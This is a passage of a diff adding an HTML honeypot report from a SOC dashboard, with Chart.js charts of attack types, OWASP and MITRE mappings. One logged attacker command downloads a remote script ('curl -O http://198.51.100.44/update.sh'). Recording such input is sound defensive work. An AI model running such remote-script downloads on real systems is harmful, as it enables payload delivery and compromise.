+                <tr><td>2026-04-20 16:26:02</td><td>80.200.46.102</td><td>cowrie.command.input</td><td>curl -O http://198.51.100.44/update.sh</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+            </tbody></table>
+            
+        </section>
+        
+
+        <div class="footer">Generated 2026-05-18 19:57:37 by Sentinel Watcher SOC Dashboard.</div>
+    </main>
+
+    <script>
+        const trendLabels = ["20:00", "21:00", "22:00", "23:00", "00:00", "01:00", "02:00", "03:00", "04:00", "05:00", "06:00", "07:00", "08:00", "09:00", "10:00", "11:00", "12:00", "13:00", "14:00", "15:00", "16:00", "17:00", "18:00", "19:00"];
+        const trendValues = [0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 6];
+        const riskLabels = ["Critical", "High", "Medium", "Low"];
+        const riskValues = [92, 0, 0, 0];
+        const attackTypeLabels = ["Payload Execution", "Credential Access", "Unauthorized Login", "Malicious File Upload", "SQL Injection", "Command Injection", "Normal Interaction", "Path Traversal"];
+        const attackTypeValues = [59, 14, 6, 5, 3, 3, 1, 1];
+        const owaspLabels = ["A03:2021 - Injection", "A07:2021 - Identification and Authentication Failures", "A05:2021 - Security Misconfiguration", "N/A - No Direct Mapping", "A01:2021 - Broken Access Control"];
+        const owaspValues = [65, 20, 5, 1, 1];
+        const mitreTacticLabels = ["Execution", "Credential Access", "Initial Access", "Reconnaissance"];
+        const mitreTacticValues = [60, 16, 14, 2];
+
+        if (Chart.defaults.global) {
+            Chart.defaults.global.defaultFontColor = '#152033';
+            Chart.defaults.global.animation = false;
+        } else {
+            Chart.defaults.color = '#152033';
+            Chart.defaults.borderColor = '#d9e2ec';
+            Chart.defaults.animation = false;
+        }
+        const palette = ['#168aad', '#2f9e72', '#c98a12', '#d64550', '#6f42c1', '#0f766e', '#f97316', '#475569'];
+
+        new Chart(document.getElementById('trendChart'), {
+            type: 'line',
+            data: {
+                labels: trendLabels,
+                datasets: [{
+                    label: 'Attacks',
+                    data: trendValues,
+                    borderColor: '#168aad',
+                    backgroundColor: 'rgba(22,138,173,0.14)',
+                    fill: true,
+                    tension: 0.35,
+                    pointRadius: 2
+                }]
+            },
+            options: {
+                responsive: true,
+                animation: false,
+                legend: { display: false },
+                scales: { yAxes: [{ ticks: { beginAtZero: true, precision: 0 } }] }
+            }
+        });
+
+        new Chart(document.getElementById('riskChart'), {
+            type: 'pie',
+            data: {
+                labels: riskLabels,
+                datasets: [{
+                    data: riskValues,
+                    backgroundColor: ['#b91c1c', '#d64550', '#c98a12', '#2f9e72'],
+                    borderColor: '#ffffff',
+                    borderWidth: 2
+                }]
+            },
+            options: { responsive: true, animation: false, legend: { position: 'bottom' } }
+        });
+
+        const renderBar = (elementId, labels, values, horizontal = true) => {
+            const canvas = document.getElementById(elementId);
+            if (!canvas) return;
+            new Chart(canvas, {
+                type: horizontal ? 'horizontalBar' : 'bar',
+                data: {
+                    labels,
+                    datasets: [{
+                        data: values,
+                        backgroundColor: labels.map((_, index) => palette[index % palette.length]),
+                        borderWidth: 0
+                    }]
+                },
+                options: {
+                    responsive: true,
+                    animation: false,
+                    legend: { display: false },
+                    scales: { xAxes: [{ ticks: { beginAtZero: true, precision: 0 } }] }
+                }
+            });
+        };
+
+        renderBar('attackTypeChart', attackTypeLabels, attackTypeValues);
+        renderBar('owaspChart', owaspLabels, owaspValues);
+        renderBar('mitreTacticChart', mitreTacticLabels, mitreTacticValues);
+    </script>
+</body>
+</html>
+    
